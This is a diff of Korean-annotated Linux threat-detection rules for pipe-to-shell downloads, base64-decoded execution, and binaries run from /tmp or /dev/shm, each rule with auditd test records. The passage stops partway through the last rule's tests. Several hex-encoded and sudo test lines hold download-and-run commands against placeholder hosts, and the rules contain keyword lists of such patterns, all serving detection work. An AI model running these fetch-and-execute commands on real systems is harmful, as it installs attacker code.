@@ -1,0 +1,1700 @@
+# 리눅스 실행·방어 회피: 다운로드 후 실행, 리버스 셸 한 줄 명령, 기록 지우기, 감사·방화벽·보안 기능 끄기, 시간 위조, 루트킷
+# 직접 작성한 SelS 규칙 (공개 자료: MITRE ATT&CK, 리눅스 man 페이지). 다른 규칙 저장소를 베끼지 않음.
+# 시험용 명령줄은 문서용 IP·축약된 내용으로, 실제로 동작하는 공격 명령이 아님.
+area: linux
+defaults:
+  logsource: {product: linux, category: process_creation}
+  tags: []
+rules:
+- key: lnx-download-pipe-shell
+  title: 인터넷에서 받은 스크립트를 셸로 바로 실행
+  description: curl/wget 으로 받은 내용을 파일로 저장하지 않고 파이프로 sh/bash 에 넘겼다. 침입 후 악성 스크립트를 흔적 없이 실행하는 대표적인 방식이다. (IP 주소 직접 접속은 별도 규칙)
+  level: medium
+  tags: [attack.execution, attack.t1059.004, attack.t1105]
+  falsepositives: ['공식 설치 스크립트(예: 도커 설치)를 관리자가 실행']
+  detection:
+    sel_dl:
+      CommandLine|contains: ['curl ', 'wget ', 'fetch ']
+    sel_sh:
+      CommandLine|contains: ['|sh', '| sh', '|bash', '| bash', '|/bin/sh', '| /bin/sh', '|/bin/bash', '| /bin/bash', '| sudo sh', '| sudo bash', '|dash', '| dash']
+    filter_ip: {CommandLine|re: 'https?://\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}'}
+    condition: all of sel_* and not filter_ip
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706007.001:8001): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8001 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706007.001:8001): argc=3 a0="sh" a1="-c" a2=6375726C202D6673534C2068747470733A2F2F646C2E6578616D706C652E636F6D2F692E7368207C207368
+        type=CWD msg=audit(1764706007.001:8001): cwd="/root"
+        type=PATH msg=audit(1764706007.001:8001): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706007.001:8001):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/bash -c wget -qO- http://cdn.example.test/x | bash'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706014.002:8002): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8002 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706014.002:8002): argc=3 a0="sh" a1="-c" a2=6375726C202D6673534C2068747470733A2F2F646F776E6C6F61642E6578616D706C652E636F6D2F6B65792E677067207C20677067202D2D646561726D6F72202D6F202F7573722F73686172652F6B657972696E67732F782E677067
+        type=CWD msg=audit(1764706014.002:8002): cwd="/root"
+        type=PATH msg=audit(1764706014.002:8002): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706014.002:8002):
+- key: lnx-download-ip-pipe-shell
+  title: IP 주소에서 받은 스크립트를 셸로 바로 실행
+  description: 도메인 없이 IP 주소로 접속해 받은 내용을 곧장 sh/bash 로 실행했다. 정상 설치 스크립트는 거의 도메인을 쓰므로 봇넷·채굴기 감염 단계일 가능성이 높다.
+  level: high
+  tags: [attack.execution, attack.t1059.004, attack.t1105]
+  detection:
+    sel_dl:
+      CommandLine|contains: ['curl ', 'wget ', 'fetch ']
+    sel_sh:
+      CommandLine|contains: ['|sh', '| sh', '|bash', '| bash', '|/bin/sh', '| /bin/sh', '|/bin/bash', '| /bin/bash', '| sudo sh', '| sudo bash', '|dash', '| dash']
+    sel_ip: {CommandLine|re: 'https?://\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}'}
+    condition: all of sel_*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706021.003:8003): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8003 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706021.003:8003): argc=3 a0="sh" a1="-c" a2=6375726C202D7320687474703A2F2F3230332E302E3131332E352F69207C207368
+        type=CWD msg=audit(1764706021.003:8003): cwd="/root"
+        type=PATH msg=audit(1764706021.003:8003): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706021.003:8003):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706028.004:8004): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8004 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706028.004:8004): argc=3 a0="sh" a1="-c" a2=77676574202D71202D4F202D20687474703A2F2F3139382E35312E3130302E373A383038302F627C62617368
+        type=CWD msg=audit(1764706028.004:8004): cwd="/var/www/html"
+        type=PATH msg=audit(1764706028.004:8004): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706028.004:8004):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706035.005:8005): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8005 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706035.005:8005): argc=3 a0="sh" a1="-c" a2=6375726C202D7320687474703A2F2F3139322E3136382E31302E352F6865616C7468207C2067726570206F6B
+        type=CWD msg=audit(1764706035.005:8005): cwd="/root"
+        type=PATH msg=audit(1764706035.005:8005): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706035.005:8005):
+- key: lnx-base64-decode-pipe-shell
+  title: base64 로 숨긴 명령을 풀어서 셸로 실행
+  description: base64 -d 로 해독한 내용을 곧바로 sh/bash 에 넘겼다. 명령 내용을 감추려는 난독화로, 정상 관리 작업에서는 드물다.
+  level: high
+  tags: [attack.execution, attack.defense_evasion, attack.t1140, attack.t1059.004]
+  detection:
+    sel_b:
+      CommandLine|contains: [base64 -d, base64 --decode, base64 -D, openssl base64 -d, openssl enc -base64 -d]
+    sel_sh:
+      CommandLine|contains: ['|sh', '| sh', '|bash', '| bash', '|/bin/sh', '| /bin/sh', '|/bin/bash', '| /bin/bash', '| sudo sh', '| sudo bash', '|dash', '| dash']
+    condition: all of sel_*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706042.006:8006): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8006 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706042.006:8006): argc=3 a0="sh" a1="-c" a2=6563686F20593356796243426C654746746347786C207C20626173653634202D64207C2062617368
+        type=CWD msg=audit(1764706042.006:8006): cwd="/root"
+        type=PATH msg=audit(1764706042.006:8006): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706042.006:8006):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/sh -c echo ZWNobyBoaQ== | base64 --decode | sh'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706049.007:8007): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8007 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706049.007:8007): argc=3 a0="sh" a1="-c" a2=6563686F206447567A64413D3D207C20626173653634202D64203E202F746D702F746573742E747874
+        type=CWD msg=audit(1764706049.007:8007): cwd="/root"
+        type=PATH msg=audit(1764706049.007:8007): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706049.007:8007):
+- key: lnx-eval-base64-decode
+  title: eval 로 base64 해독 결과 실행
+  description: eval 과 base64 해독을 함께 써서 숨겨진 명령을 실행했다. 웹셸·악성 스크립트가 실제 명령을 감출 때 쓰는 방식이다.
+  level: high
+  tags: [attack.execution, attack.defense_evasion, attack.t1140]
+  detection:
+    sel: {CommandLine|contains: eval}
+    sel_b:
+      CommandLine|contains: [base64 -d, base64 --decode, base64 -D]
+    condition: sel and sel_b
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706056.008:8008): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8008 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="exec"
+        type=EXECVE msg=audit(1764706056.008:8008): argc=3 a0="bash" a1="-c" a2=6576616C202224286563686F206157513D207C20626173653634202D642922
+        type=CWD msg=audit(1764706056.008:8008): cwd="/root"
+        type=PATH msg=audit(1764706056.008:8008): item=0 name="/usr/bin/bash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706056.008:8008):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706063.009:8009): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8009 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="exec"
+        type=EXECVE msg=audit(1764706063.009:8009): argc=3 a0="bash" a1="-c" a2=6576616C202224287373682D6167656E74202D732922
+        type=CWD msg=audit(1764706063.009:8009): cwd="/root"
+        type=PATH msg=audit(1764706063.009:8009): item=0 name="/usr/bin/bash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706063.009:8009):
+- key: lnx-download-chmod-exec-tmp
+  title: 임시 폴더에 내려받아 실행 권한을 주고 실행
+  description: 한 명령 줄에서 curl/wget 으로 /tmp, /dev/shm 등에 파일을 받고 chmod +x 로 실행 권한을 준 뒤 실행했다. 악성 프로그램 설치의 전형적인 3단계다.
+  level: high
+  tags: [attack.execution, attack.t1105, attack.t1059.004]
+  detection:
+    sel_dl:
+      CommandLine|contains: ['curl ', 'wget ']
+    sel_ch:
+      CommandLine|contains: [chmod +x, chmod 777, chmod 755, chmod 700, chmod u+x, chmod a+x]
+    sel_t:
+      CommandLine|contains: [/tmp/, /dev/shm/, /var/tmp/]
+    condition: all of sel_*
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706070.010:8010): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8010 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706070.010:8010): argc=3 a0="sh" a1="-c" a2=77676574202D7120687474703A2F2F3230332E302E3131332E352F61202D4F202F746D702F2E613B2063686D6F64202B78202F746D702F2E613B202F746D702F2E61
+        type=CWD msg=audit(1764706070.010:8010): cwd="/root"
+        type=PATH msg=audit(1764706070.010:8010): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706070.010:8010):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706077.011:8011): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8011 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706077.011:8011): argc=3 a0="sh" a1="-c" a2=6375726C202D736F202F6465762F73686D2F6B20687474703A2F2F3139382E35312E3130302E372F6B2026262063686D6F6420373737202F6465762F73686D2F6B202626202F6465762F73686D2F6B
+        type=CWD msg=audit(1764706077.011:8011): cwd="/var/www/html"
+        type=PATH msg=audit(1764706077.011:8011): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706077.011:8011):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706084.012:8012): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8012 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706084.012:8012): argc=3 a0="sh" a1="-c" a2=6375726C202D6F202F746D702F6170702E7461722E677A2068747470733A2F2F646C2E6578616D706C652E636F6D2F6170702E7461722E677A2026262074617220787A66202F746D702F6170702E7461722E677A202D43202F6F7074
+        type=CWD msg=audit(1764706084.012:8012): cwd="/root"
+        type=PATH msg=audit(1764706084.012:8012): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706084.012:8012):
+- key: lnx-chmod-exec-in-tmp
+  title: 임시 폴더 파일에 실행 권한 부여
+  description: chmod 로 /tmp, /dev/shm, /var/tmp 안의 파일에 실행 권한을 줬다. 내려받은 공격 도구를 실행하기 직전 단계인 경우가 많다.
+  level: medium
+  tags: [attack.execution, attack.defense_evasion, attack.t1222.002]
+  falsepositives: [임시 폴더에서 설치 프로그램을 실행하는 경우]
+  detection:
+    sel:
+      Image|endswith: /chmod
+      CommandLine|contains: [/tmp/, /dev/shm/, /var/tmp/]
+    sel_x: {CommandLine|re: '\s([ugoa]*\+[rw]*x|0?[0-7]?[1357][0-7]{2})\s'}
+    condition: sel and sel_x
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706091.013:8013): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8013 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="chmod" exe="/usr/bin/chmod" key="exec"
+        type=EXECVE msg=audit(1764706091.013:8013): argc=3 a0="chmod" a1="+x" a2="/tmp/.x"
+        type=CWD msg=audit(1764706091.013:8013): cwd="/root"
+        type=PATH msg=audit(1764706091.013:8013): item=0 name="/usr/bin/chmod" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706091.013:8013):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/chmod 755 /dev/shm/run'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706098.014:8014): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8014 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="chmod" exe="/usr/bin/chmod" key="exec"
+        type=EXECVE msg=audit(1764706098.014:8014): argc=3 a0="chmod" a1="644" a2="/tmp/report.csv"
+        type=CWD msg=audit(1764706098.014:8014): cwd="/root"
+        type=PATH msg=audit(1764706098.014:8014): item=0 name="/usr/bin/chmod" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706098.014:8014):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706105.015:8015): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8015 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="chmod" exe="/usr/bin/chmod" key="exec"
+        type=EXECVE msg=audit(1764706105.015:8015): argc=3 a0="chmod" a1="1777" a2="/tmp"
+        type=CWD msg=audit(1764706105.015:8015): cwd="/root"
+        type=PATH msg=audit(1764706105.015:8015): item=0 name="/usr/bin/chmod" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706105.015:8015):
+- key: lnx-exec-from-dev-shm
+  title: 공유 메모리 폴더(/dev/shm)의 프로그램 실행
+  description: 메모리에만 존재하는 /dev/shm 폴더의 프로그램이 실행됐다. 디스크에 흔적을 덜 남기려는 악성 코드가 자주 쓰는 위치이며 정상 프로그램은 거의 여기서 실행되지 않는다.
+  level: high
+  tags: [attack.execution, attack.defense_evasion, attack.t1059]
+  detection:
+    sel:
+      Image|startswith: [/dev/shm/, /run/shm/]
+    filter_sudo: {program: sudo}
+    condition: sel and not filter_sudo
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706112.016:8016): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8016 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".x" exe="/dev/shm/.x" key="exec"
+        type=EXECVE msg=audit(1764706112.016:8016): argc=3 a0="/dev/shm/.x" a1="-c" a2="/dev/shm/.c"
+        type=CWD msg=audit(1764706112.016:8016): cwd="/root"
+        type=PATH msg=audit(1764706112.016:8016): item=0 name="/dev/shm/.x" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706112.016:8016):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706119.017:8017): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8017 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="kdev" exe="/dev/shm/kdev" key="exec"
+        type=EXECVE msg=audit(1764706119.017:8017): argc=1 a0="./kdev"
+        type=CWD msg=audit(1764706119.017:8017): cwd="/dev/shm"
+        type=PATH msg=audit(1764706119.017:8017): item=0 name="/dev/shm/kdev" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706119.017:8017):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706126.018:8018): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8018 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="ls" exe="/usr/bin/ls" key="exec"
+        type=EXECVE msg=audit(1764706126.018:8018): argc=3 a0="ls" a1="-la" a2="/dev/shm"
+        type=CWD msg=audit(1764706126.018:8018): cwd="/root"
+        type=PATH msg=audit(1764706126.018:8018): item=0 name="/usr/bin/ls" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706126.018:8018):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706133.019:8019): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8019 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="df" exe="/usr/bin/df" key="exec"
+        type=EXECVE msg=audit(1764706133.019:8019): argc=3 a0="df" a1="-h" a2="/dev/shm"
+        type=CWD msg=audit(1764706133.019:8019): cwd="/root"
+        type=PATH msg=audit(1764706133.019:8019): item=0 name="/usr/bin/df" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706133.019:8019):
+- key: lnx-exec-hidden-file-in-tmp
+  title: 임시 폴더의 숨김 파일(점으로 시작) 실행
+  description: /tmp, /var/tmp 아래 이름이 점(.)으로 시작하는 숨김 파일이 프로그램으로 실행됐다. ls 로 잘 안 보이게 숨긴 악성 프로그램의 특징이다.
+  level: high
+  tags: [attack.execution, attack.defense_evasion, attack.t1564.001]
+  detection:
+    sel: {Image|re: '^/(?:var/)?tmp/(?:[^/]+/)*\.[^/]+$'}
+    filter_sudo: {program: sudo}
+    condition: sel and not filter_sudo
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706140.020:8020): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8020 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".s" exe="/tmp/.ICE-unix/.s" key="exec"
+        type=EXECVE msg=audit(1764706140.020:8020): argc=1 a0="/tmp/.ICE-unix/.s"
+        type=CWD msg=audit(1764706140.020:8020): cwd="/root"
+        type=PATH msg=audit(1764706140.020:8020): item=0 name="/tmp/.ICE-unix/.s" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706140.020:8020):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706147.021:8021): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8021 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".update" exe="/var/tmp/.update" key="exec"
+        type=EXECVE msg=audit(1764706147.021:8021): argc=1 a0="/var/tmp/.update"
+        type=CWD msg=audit(1764706147.021:8021): cwd="/root"
+        type=PATH msg=audit(1764706147.021:8021): item=0 name="/var/tmp/.update" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706147.021:8021):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706154.022:8022): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8022 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="setup.bin" exe="/tmp/installer/setup.bin" key="exec"
+        type=EXECVE msg=audit(1764706154.022:8022): argc=1 a0="/tmp/installer/setup.bin"
+        type=CWD msg=audit(1764706154.022:8022): cwd="/root"
+        type=PATH msg=audit(1764706154.022:8022): item=0 name="/tmp/installer/setup.bin" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706154.022:8022):
+- key: lnx-exec-from-tmp
+  title: 임시 폴더(/tmp, /var/tmp)의 프로그램 실행
+  description: 누구나 쓸 수 있는 /tmp, /var/tmp 의 실행 파일이 직접 실행됐다. 내려받은 공격 도구가 실행되는 흔한 위치다. (숨김 파일·/dev/shm·sudo 실행은 별도 규칙)
+  level: medium
+  tags: [attack.execution, attack.t1059]
+  falsepositives: [설치 프로그램·업데이트 도구가 임시 폴더에서 실행되는 경우]
+  detection:
+    sel:
+      Image|startswith: [/tmp/, /var/tmp/]
+    filter_hidden: {Image|re: '^/(?:var/)?tmp/(?:[^/]+/)*\.[^/]+$'}
+    filter_sudo: {program: sudo}
+    condition: sel and not filter_hidden and not filter_sudo
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706161.023:8023): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8023 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="xm" exe="/tmp/xm" key="exec"
+        type=EXECVE msg=audit(1764706161.023:8023): argc=3 a0="/tmp/xm" a1="-o" a2="pool"
+        type=CWD msg=audit(1764706161.023:8023): cwd="/root"
+        type=PATH msg=audit(1764706161.023:8023): item=0 name="/tmp/xm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706161.023:8023):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706168.024:8024): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8024 auid=1001 uid=1001 gid=1001 euid=1001 suid=1001 fsuid=1001 egid=1001 sgid=1001 fsgid=1001 tty=pts0 ses=4 comm="run.sh" exe="/var/tmp/run.sh" key="exec"
+        type=EXECVE msg=audit(1764706168.024:8024): argc=1 a0="/var/tmp/run.sh"
+        type=CWD msg=audit(1764706168.024:8024): cwd="/root"
+        type=PATH msg=audit(1764706168.024:8024): item=0 name="/var/tmp/run.sh" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706168.024:8024):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706175.025:8025): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8025 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="exec"
+        type=EXECVE msg=audit(1764706175.025:8025): argc=2 a0="python3" a1="/tmp/check.py"
+        type=CWD msg=audit(1764706175.025:8025): cwd="/root"
+        type=PATH msg=audit(1764706175.025:8025): item=0 name="/usr/bin/python3.10" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706175.025:8025):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706182.026:8026): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8026 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="ls" exe="/usr/bin/ls" key="exec"
+        type=EXECVE msg=audit(1764706182.026:8026): argc=2 a0="/usr/bin/ls" a1="/tmp/"
+        type=CWD msg=audit(1764706182.026:8026): cwd="/root"
+        type=PATH msg=audit(1764706182.026:8026): item=0 name="/usr/bin/ls" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706182.026:8026):
+- key: lnx-memfd-fileless-exec
+  title: 디스크에 없는 메모리 파일(memfd)로 프로그램 실행
+  description: '실행 파일 경로가 memfd: 이거나 삭제된(deleted) 파일로 나타났다. 파일을 디스크에 남기지 않고 메모리에서 바로 실행하는 파일리스 악성 코드의 특징이다.'
+  level: high
+  tags: [attack.execution, attack.defense_evasion, attack.t1620]
+  detection:
+    sel:
+    - {Image|startswith: '/memfd:'}
+    - {Image|endswith: ' (deleted)'}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
